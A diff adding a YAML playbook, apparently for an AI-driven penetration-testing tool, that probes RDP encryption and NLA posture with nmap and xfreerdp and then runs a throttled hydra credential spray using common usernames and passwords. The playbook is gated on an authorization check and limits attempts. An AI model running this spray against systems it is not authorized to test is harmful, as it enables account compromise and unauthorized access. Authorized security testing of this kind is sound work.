@@ -1,0 +1,106 @@
+id: rdp-spray
+match:
+  goal_type: [exploit]
+  asset_type: [service, ip]
+  prior_state:
+    - target-authorization-confirmed
+notes: "NLA/encryption posture probe and a lockout-aware RDP credential spray against authorized {host}:3389. nmap reports the rdp-enum-encryption/rdp-ntlm-info posture and xfreerdp performs a single negotiation check, so the BlueKeep (CVE-2019-0708) decision is a non-exploiting pre-auth posture read, never an exploit. The spray runs hydra one credential pair at a time with a single connection thread, an inter-attempt delay, a hard attempt cap and a stop condition after repeated failures; attempted passwords are masked before they can reach the activity log, context or the graph. Every command is bounded by timeout and no command is evaluated through eval."
+vars: [host]
+steps:
+  - tool: bash
+    params:
+      command: |
+        for b in bash xfreerdp hydra nmap; do
+          if command -v "$b" >/dev/null 2>&1; then
+            echo "tool_$b=present"
+          else
+            echo "tool_$b=absent"
+          fi
+        done
+        if ! command -v xfreerdp >/dev/null 2>&1 && ! command -v hydra >/dev/null 2>&1 && ! command -v nmap >/dev/null 2>&1; then
+          echo "rdp_tools=all_absent skip"
+          exit 0
+        fi
+        command -v xfreerdp >/dev/null 2>&1 || echo "xfreerdp=absent probe=skipped"
+    needs_llm: false
+    timeout_seconds: 15
+    continue_on_error: false
+    transport: proxy
+  - tool: bash
+    params:
+      command: |
+        host='{host}'
+        if command -v nmap >/dev/null 2>&1; then
+          timeout 120 nmap -Pn -p 3389 --script rdp-enum-encryption,rdp-ntlm-info "$host" 2>&1 | head -n 120
+        else
+          echo "nmap=absent encryption_posture=skipped"
+        fi
+        if command -v xfreerdp >/dev/null 2>&1; then
+          timeout 25 xfreerdp /v:"$host":3389 /cert:ignore /timeout:8000 +auth-only 2>&1 | head -n 40 || true
+        else
+          echo "xfreerdp=absent negotiation_probe=skipped"
+        fi
+        echo "bluekeep_check=nla_posture_only non_exploiting"
+    needs_llm: false
+    timeout_seconds: 160
+    continue_on_error: true
+    transport: proxy
+  - tool: bash
+    params:
+      command: |
+        command -v hydra >/dev/null 2>&1 || { echo "hydra=absent spray=skipped"; exit 0; }
+        host='{host}'
+        threads=1
+        delay_seconds=5
+        max_attempts=6
+        stop_after_failures=3
+        users=$(mktemp)
+        passes=$(mktemp)
+        trap 'rm -f "$users" "$passes"' EXIT
+        if [ -r /usr/share/seclists/Usernames/top-usernames-shortlist.txt ]; then
+          head -n 3 /usr/share/seclists/Usernames/top-usernames-shortlist.txt > "$users"
+        else
+          printf 'administrator\nguest\n' > "$users"
+        fi
+        if [ -r /usr/share/seclists/Passwords/Common-Credentials/10-million-password-list-top-100.txt ]; then
+          head -n 3 /usr/share/seclists/Passwords/Common-Credentials/10-million-password-list-top-100.txt > "$passes"
+        else
+          printf 'Password1\nWelcome1\n' > "$passes"
+        fi
+        attempt=0
+        failures=0
+        while read -r user; do
+          while read -r pass; do
+            [ "$attempt" -ge "$max_attempts" ] && break
+            attempt=$((attempt + 1))
+            out=$(timeout 45 hydra -l "$user" -p "$pass" -t "$threads" -W 2 -f "rdp://$host" 2>&1)
+            rc=$?
+            printf '%s\n' "$out" | sed -E 's/(password:[[:space:]]*).*/\1***masked***/I' | head -n 20
+            if [ "$rc" -eq 0 ]; then
+              echo "spray_result=success attempts=$attempt"
+              break 2
+            fi
+            failures=$((failures + 1))
+            if [ "$failures" -ge "$stop_after_failures" ]; then
+              echo "spray_stopped=repeated_failures failures=$failures attempts=$attempt"
+              break 2
+            fi
+            sleep "$delay_seconds"
+          done < "$passes"
+        done < "$users"
+        echo "spray_done=attempts=$attempt failures=$failures"
+      threads: 1
+      delay_seconds: 5
+      max_attempts: 6
+      stop_after_failures: 3
+    needs_llm: false
+    timeout_seconds: 300
+    continue_on_error: true
+    transport: proxy
+  - tool: bash
+    params:
+      handoff: planner
+      objective: 'Use the NLA/encryption posture and the masked RDP spray result for {host} to decide whether a confirmed access path exists; record only confirmed access with report_finding and never persist raw credentials.'
+    needs_llm: true
+    timeout_seconds: 1
+    continue_on_error: false
